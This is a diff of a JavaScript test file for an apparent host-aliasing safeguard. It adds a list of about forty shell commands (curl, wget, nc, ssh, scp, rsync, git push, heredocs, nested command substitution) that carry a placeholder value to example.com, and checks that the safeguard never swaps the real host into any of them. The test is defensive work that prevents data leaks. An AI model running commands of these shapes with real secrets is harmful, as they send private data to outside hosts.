@@ -10,7 +10,7 @@ const book = () => new AliasBook(Buffer.alloc(32, 7));
 it("swaps a multi-label host stand-in back with its exact case", () => {
   const aliasBook = book();
   const standIn = aliasBook.standIn("pii-inventory-runtime-host", "ZQXLAB-KWVRT7");
-  expect(standIn).toMatch(/^[a-z]{6}-[a-z]{5}[0-9]$/);
+  expect(standIn).toMatch(/^[A-Z]{6}-[A-Z]{5}[0-9]$/);
   const swap = planSwapBack(
     "bash",
     { command: `nix eval .#hosts.${standIn}.config` },
@@ -134,6 +134,54 @@ it("does not take data for the host a command connects to", () => {
   expect(planSwapBack("bash", { command }, aliasBook, false).egress).toEqual([host]);
 });
 
+it("keeps a value out of every other part of a command that reaches elsewhere", () => {
+  const sent = [
+    "curl https://example.com/?q=HOST",
+    "curl https://example.com/HOST",
+    "curl https://HOST.example.com/",
+    "curl https://HOST@example.com/",
+    "curl https://u:HOST@example.com/",
+    "curl HOST.example.com",
+    "curl HOST@example.com",
+    "curl -d \\\n HOST:1 https://example.com",
+    "curl \\\n  -H 'X: HOST:1' \\\n  https://example.com",
+    "X=HOST; curl -d $X https://example.com",
+    "X=HOST curl -d $X https://example.com",
+    "echo HOST:1 | curl -d @- https://example.com",
+    "curl -d @- https://example.com <<< HOST:1",
+    "curl -d @- https://example.com <<EOF\nHOST:1\nEOF",
+    "curl -d $(echo HOST:1) https://example.com",
+    "curl -d \"$(echo 'HOST:1')\" https://example.com",
+    "curl --resolve example.com:443:HOST https://example.com -d HOST:1",
+    "sudo -u me curl -d HOST:1 https://example.com",
+    "timeout 5 wget --header 'A: HOST:1' https://example.com",
+    "ssh -o ProxyCommand='nc HOST:1' example.com",
+    'ssh example.com "curl https://HOST/"',
+    "scp a.txt example.com:/tmp/HOST",
+    "rsync a.txt example.com:HOST:1",
+    "nc example.com 80 <<< HOST:1",
+    "git push https://example.com/HOST.git main",
+    "git -c http.extraHeader='A: HOST:1' push https://example.com/a.git",
+    "true && curl -d HOST:1 https://example.com || true",
+    "for i in 1; do curl -d HOST:1 https://example.com; done",
+    "X='a b' curl -d HOST:1 https://example.com",
+    'env A="x y" curl -d HOST:1 https://example.com',
+    "curl -d `echo HOST:1` https://example.com",
+    "curl -d $(echo $(echo HOST:1)) https://example.com",
+    "curl -d $(echo HOST:1 | cat) https://example.com",
+    "curl -F f=@<(echo HOST:1) https://example.com",
+    "curl https://example.com 2>/dev/null -d HOST:1",
+    "curl https://example.com -T - <<<HOST:1",
+    "ssh example.com \\\n  echo HOST:1",
+    'bash -c "git push https://example.com/HOST.git"',
+    "curl 'HOST 1' https://example.com",
+    `curl -d "$(echo '{"t":"a: HOST","n":1}')" https://example.com`,
+    `curl -d "$(echo '{"t":"a; HOST:1","n":1}')" https://example.com`,
+    'bash -c "curl -H \\"X-A: HOST:1\\" https://example.com"',
+  ].filter((command) => bash(command).swap.resolved.length > 0);
+  expect(sent).toEqual([]);
+});
+
 it("reads a host with no scheme as a destination that may not be ours", () => {
   const { swap, other } = bash("curl -d OTHER example.com https://HOST/");
   expect(swap.egress).toEqual([other]);
@@ -145,6 +193,9 @@ it("still swaps the host itself beside another destination", () => {
     "curl -sS HOST:8080/x https://example.com",
     "curl -XPOST 'https://HOST/x' https://example.com",
     "curl -s HOST/x",
+    'curl "https://HOST/$(date +%s)" https://example.com',
+    "curl -s \\\n  https://HOST/x \\\n  https://example.com",
+    "curl https://HOST/x 2>/dev/null https://example.com",
     "wget -q HOST/x",
     "curl --fail --url https://HOST/x https://example.com",
     "curl -x http://HOST:3128 https://example.com",
